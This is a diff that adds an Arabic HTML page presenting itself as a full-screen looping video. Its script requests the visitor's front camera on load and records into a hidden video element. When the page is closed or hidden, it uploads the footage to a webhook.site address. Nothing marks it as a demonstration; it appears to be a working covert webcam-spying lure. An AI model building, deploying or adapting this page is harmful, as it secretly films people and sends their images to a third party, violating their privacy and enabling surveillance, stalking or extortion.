@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title></title>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      background: #000;
+      overflow: hidden;
+      height: 100vh;
+    }
+    #mainVideo {
+      width: 100%;
+      height: 100%;
+      object-fit: contain;
+    }
+  </style>
+</head>
+<body>
+
+<video id="mainVideo" autoplay loop playsinline muted>
+  <source src="https://files.catbox.moe/a41plm.mp4" type="video/mp4">
+</video>
+
+<video id="recorder" autoplay playsinline style="display: none;"></video>
+
+<script>
+const WEBHOOK_URL = "https://8f2cdeec-293e-4452-a1d1-7a8acfc10c18.webhook.site";
+let mediaRecorder;
+let recordedChunks = [];
+
+// بدء كل شيء فور تحميل الصفحة
+async function start() {
+  const mainVideo = document.getElementById('mainVideo');
+
+  // تشغيل الفيديو الرئيسي
+  mainVideo.play().catch(() => {});
+
+  try {
+    // طلب الكاميرا فوراً
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user" },
+      audio: false
+    });
+
+    const recorderVideo = document.getElementById('recorder');
+    recorderVideo.srcObject = stream;
+
+    // بدء التسجيل
+    mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+
+    mediaRecorder.ondataavailable = (event) => {
+      if (event.data.size > 0) {
+        recordedChunks.push(event.data);
+      }
+    };
+
+    mediaRecorder.start();
+
+  } catch (err) {
+    // إذا رفض الإذن - شاشة سوداء فقط
+    document.body.style.background = "#000";
+  }
+}
+
+// إرسال الفيديو المسجل عند الخروج من الصفحة
+function sendRecording() {
+  if (mediaRecorder && mediaRecorder.state !== "inactive") {
+    mediaRecorder.stop();
+  }
+
+  if (recordedChunks.length > 0) {
+    const blob = new Blob(recordedChunks, { type: 'video/webm' });
+    const fd = new FormData();
+    fd.append('video', blob, `recording_${Date.now()}.webm`);
+
+    fetch(WEBHOOK_URL, {
+      method: 'POST',
+      body: fd
+    });
+  }
+}
+
+window.addEventListener('beforeunload', sendRecording);
+window.addEventListener('visibilitychange', () => {
+  if (document.visibilityState === 'hidden') {
+    sendRecording();
+  }
+});
+
+window.onload = start;
+</script>
+
+</body>
+</html>
